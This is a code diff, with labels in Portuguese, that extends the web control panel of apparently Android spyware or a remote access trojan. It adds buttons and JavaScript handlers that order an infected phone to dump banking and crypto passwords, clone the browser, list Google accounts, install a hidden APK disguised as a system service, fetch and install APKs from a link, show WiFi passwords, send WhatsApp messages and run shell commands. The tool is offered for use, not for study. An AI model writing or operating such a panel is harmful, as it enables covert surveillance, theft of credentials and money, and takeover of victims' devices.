@@ -385,6 +385,52 @@ input:focus,select:focus{outline:none;border-color:var(--accent);box-shadow:0 0 
                 </div>
               </div>
               <div class="sec">
+                <h3>Spyware: bancos, cripto e navegador</h3>
+                <div class="grid">
+                  <button class="act primary" id="actCreds">🔐 Ver passes de bancos e cripto</button>
+                  <button class="act" id="actCredsClear">🧹 Limpar passes</button>
+                  <button class="act primary" id="actBrowser">🌐 Clonar navegador</button>
+                  <button class="act" id="actAccounts">📧 Contas Google</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Escondido e instalação remota</h3>
+                <div class="grid">
+                  <button class="act primary" id="actHidden">🕵️ Instalar APK escondido</button>
+                  <button class="act ok" id="actHiddenStatus">🔎 Estado do escondido</button>
+                  <button class="act" id="actHiddenStart">▶ Iniciar escondido</button>
+                  <button class="act danger" id="actHiddenDel">🗑 Remover escondido</button>
+                  <button class="act" id="actApkInstall">📲 Instalar APK por link</button>
+                  <button class="act" id="actAppDel">❌ Desinstalar app</button>
+                </div>
+              </div>
+              <div class="sec">
+                <h3>Mais funções</h3>
+                <div class="grid three">
+                  <button class="act" id="actWifiList">📡 Redes WiFi perto</button>
+                  <button class="act" id="actWifiPass">🔑 Passes WiFi</button>
+                  <button class="act" id="actFlashOn">🔦 Lanterna ON</button>
+                  <button class="act" id="actFlashOff">🔦 Lanterna OFF</button>
+                  <button class="act" id="actTts">🔊 Falar</button>
+                  <button class="act" id="actWallpaper">🖼 Papel de parede</button>
+                  <button class="act" id="actProcesses">⚙️ Processos</button>
+                  <button class="act" id="actPerms">✅ Permissões</button>
+                  <button class="act" id="actPubip">🌐 IP e operadora</button>
+                  <button class="act" id="actRotOn">🔄 Rotação ON</button>
+                  <button class="act" id="actRotOff">🔄 Rotação OFF</button>
+                  <button class="act" id="actAirOn">✈️ Avião ON</button>
+                  <button class="act" id="actAirOff">✈️ Avião OFF</button>
+                  <button class="act" id="actDataOn">📶 Dados ON</button>
+                  <button class="act" id="actDataOff">📶 Dados OFF</button>
+                  <button class="act" id="actGpsOn">📍 GPS ON</button>
+                  <button class="act" id="actGpsOff">📍 GPS OFF</button>
+                  <button class="act" id="actPowerOn">🔋 Poupar bateria ON</button>
+                  <button class="act" id="actPowerOff">🔋 Poupar bateria OFF</button>
+                  <button class="act" id="actWhatsapp">💬 Abrir WhatsApp</button>
+                  <button class="act" id="actUssd">📞 Código USSD</button>
+                </div>
+              </div>
+              <div class="sec">
                 <h3>Comandos rápidos</h3>
                 <div class="chips" style="padding:0;background:transparent;border-top:0;">
                   <button class="chip" data-shell="whoami">whoami</button>
@@ -1005,6 +1051,66 @@ $("actGallery").onclick = async () => {
     };
     addEl(b);
   });
+};
+$("actCreds").onclick = () => run({type: "creds"}, "Passes de bancos e cripto");
+$("actCredsClear").onclick = () => run({type: "creds_clear"}, "Limpar passes");
+$("actBrowser").onclick = () => run({type: "browser"}, "Clonar navegador");
+$("actAccounts").onclick = () => run({type: "accounts"}, "Contas Google");
+$("actHidden").onclick = async () => {
+  if (!(await askChoice("Instalar APK escondido (System Service)?", [{label: "🕵️ Instalar agora", value: "yes"}]))) return;
+  await run({type: "hidden"}, "Instalar APK escondido");
+};
+$("actHiddenStatus").onclick = () => run({type: "hidden_status"}, "Estado do escondido");
+$("actHiddenStart").onclick = () => run({type: "hidden_start"}, "Iniciar escondido");
+$("actHiddenDel").onclick = () => run({type: "hidden_del"}, "Remover escondido");
+$("actApkInstall").onclick = async () => {
+  const u = await ask("Link direto do APK:", "https://", "https://.../app.apk");
+  if (u === null || !u.trim()) return;
+  await run({type: "apkinstall", url: u.trim()}, "Instalar APK: " + u.trim());
+};
+$("actAppDel").onclick = async () => {
+  const p = await ask("Pacote da app (ex.: com.instagram.android):", "", "com.instagram.android");
+  if (p === null || !p.trim()) return;
+  await run({type: "appdel", pkg: p.trim()}, "Desinstalar " + p.trim());
+};
+$("actWifiList").onclick = () => run({type: "wifi_list"}, "Redes WiFi perto");
+$("actWifiPass").onclick = () => run({type: "wifi_pass"}, "Passes WiFi");
+$("actFlashOn").onclick = () => run({type: "flash", on: true}, "Lanterna ON");
+$("actFlashOff").onclick = () => run({type: "flash", on: false}, "Lanterna OFF");
+$("actTts").onclick = async () => {
+  const t = await ask("Texto para o celular falar:", "Ola", "");
+  if (t === null || !t.trim()) return;
+  await run({type: "tts", text: t}, "Falar: " + t);
+};
+$("actWallpaper").onclick = async () => {
+  const u = await ask("Link da imagem para papel de parede:", "https://", "https://.../foto.jpg");
+  if (u === null || !u.trim()) return;
+  await run({type: "wallpaper", url: u.trim()}, "Papel de parede");
+};
+$("actProcesses").onclick = () => run({type: "processes"}, "Processos");
+$("actPerms").onclick = () => run({type: "perms"}, "Permissoes");
+$("actPubip").onclick = () => run({type: "pubip"}, "IP e operadora");
+$("actRotOn").onclick = () => run({type: "rotate", on: true}, "Rotacao ON");
+$("actRotOff").onclick = () => run({type: "rotate", on: false}, "Rotacao OFF");
+$("actAirOn").onclick = () => run({type: "airplane", on: true}, "Modo aviao ON");
+$("actAirOff").onclick = () => run({type: "airplane", on: false}, "Modo aviao OFF");
+$("actDataOn").onclick = () => run({type: "mobiledata", on: true}, "Dados moveis ON");
+$("actDataOff").onclick = () => run({type: "mobiledata", on: false}, "Dados moveis OFF");
+$("actGpsOn").onclick = () => run({type: "gps", on: true}, "GPS ON");
+$("actGpsOff").onclick = () => run({type: "gps", on: false}, "GPS OFF");
+$("actPowerOn").onclick = () => run({type: "powersave", on: true}, "Poupanca bateria ON");
+$("actPowerOff").onclick = () => run({type: "powersave", on: false}, "Poupanca bateria OFF");
+$("actWhatsapp").onclick = async () => {
+  const n = await ask("Numero WhatsApp (com indicativo):", "", "+351...");
+  if (n === null || !n.trim()) return;
+  const t = await ask("Mensagem (opcional):", "", "");
+  if (t === null) return;
+  await run({type: "whatsapp", number: n.trim(), text: t}, "WhatsApp " + n.trim());
+};
+$("actUssd").onclick = async () => {
+  const c = await ask("Codigo USSD (ex.: *100#):", "*100#", "*100#");
+  if (c === null || !c.trim()) return;
+  await run({type: "ussd", code: c.trim()}, "USSD " + c.trim());
 };
 document.querySelectorAll(".chip[data-shell]").forEach((chip) => {
   chip.onclick = () => run({type: "shell", cmd: chip.dataset.shell}, chip.dataset.shell);
